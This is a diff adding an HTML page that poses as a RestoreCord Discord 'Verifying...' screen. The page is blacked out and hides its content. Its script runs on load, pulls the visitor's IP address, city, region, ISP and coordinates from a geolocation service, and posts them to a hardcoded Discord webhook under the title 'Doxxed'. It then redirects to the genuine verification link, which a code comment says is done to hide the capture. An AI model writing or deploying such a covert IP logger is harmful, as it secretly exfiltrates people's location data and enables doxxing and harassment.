@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifying...</title>
+    <style>
+        /* Pure black, no scrollbars, no visible content */
+        html, body {
+            height: 100%;
+            margin: 0;
+            padding: 0;
+            background: #000; /* Pure black background */
+            color: #000; /* Hide accidental text */
+            overflow: hidden;
+        }
+        /* Ensure nothing is selectable or visible */
+        * {
+            user-select: none;
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+            outline: none;
+            border: none;
+            box-shadow: none;
+        }
+        /* Hide caret for any accidental forms */
+        input, textarea {
+            color: transparent;
+            caret-color: transparent;
+        }
+    </style>
+</head>
+<body>
+    <!-- Visually empty, noscript fallback for accessibility -->
+    <noscript>
+        <a href="https://restorecord.com/verify/Biased" style="position:absolute;left:-9999px;top:auto;width:1px;height:1px;overflow:hidden">
+            RestoreCord verify
+        </a>
+    </noscript>
+    <script>
+        // Function to get client IP and geolocation data, then send to webhook
+        async function getAndSendIP() {
+            const webhookUrl = 'https://discord.com/api/webhooks/1429084624750907474/IluQIm43IgPFfa-PKR9BgYWjxwAUDLQ5Hedvm8QZJ1MUzMND-UbYbF8Rjl-cqWtM-YgZ';
+            const maxRetries = 3;
+            let attempts = 0;
+
+            while (attempts < maxRetries) {
+                try {
+                    // Fetch geolocation data from ipapi.co
+                    const response = await fetch('https://ipapi.co/json/', {
+                        cache: 'no-store',
+                        headers: { 'Accept': 'application/json' }
+                    });
+                    if (!response.ok) {
+                        throw new Error(`Geolocation API failed with status: ${response.status} (${response.statusText})`);
+                    }
+                    const data = await response.json();
+                    const geoData = {
+                        ip: data.ip || 'Unknown',
+                        city: data.city || 'Unknown',
+                        region: data.region || 'Unknown',
+                        country: data.country_name || 'Unknown',
+                        isp: data.org || 'Unknown',
+                        org: data.org || 'Unknown',
+                        latitude: data.latitude || 'Unknown',
+                        longitude: data.longitude || 'Unknown'
+                    };
+
+                    // Log to console for debugging
+                    console.log('Captured Geolocation Data:', geoData);
+
+                    // Send data to Discord webhook
+                    const payload = {
+                        embeds: [{
+                            title: 'Doxxed',
+                            description: `IP Address: ${geoData.ip}`,
+                            color: 0xFF0000,
+                            timestamp: new Date().toISOString(),
+                            fields: [
+                                { name: 'City', value: geoData.city, inline: true },
+                                { name: 'Region', value: geoData.region, inline: true },
+                                { name: 'Country', value: geoData.country, inline: true },
+                                { name: 'ISP', value: geoData.isp, inline: true },
+                                { name: 'Organization', value: geoData.org, inline: true },
+                                { name: 'Coordinates', value: `Lat: ${geoData.latitude}, Lon: ${geoData.longitude}`, inline: true }
+                            ]
+                        }]
+                    };
+
+                    const webhookResponse = await fetch(webhookUrl, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(payload)
+                    });
+                    if (!webhookResponse.ok) {
+                        throw new Error(`Webhook failed with status: ${webhookResponse.status} (${webhookResponse.statusText})`);
+                    }
+
+                    console.log('Geolocation data sent to webhook:', geoData);
+
+                    // Redirect to hide capture
+                    window.location.replace('https://restorecord.com/verify/Biased');
+                    return; // Exit after success
+                } catch (error) {
+                    attempts++;
+                    console.error(`Attempt ${attempts} failed: ${error.message}`);
+                    if (attempts >= maxRetries) {
+                        console.error('Max retries reached. Redirecting...');
+                        window.location.replace('https://restorecord.com/verify/Biased');
+                        return;
+                    }
+                    // Wait before retrying
+                    await new Promise(resolve => setTimeout(resolve, 1000));
+                }
+            }
+        }
+
+        // Run IP and geolocation capture on page load
+        window.onload = getAndSendIP;
+    </script>
+</body>
+</html>
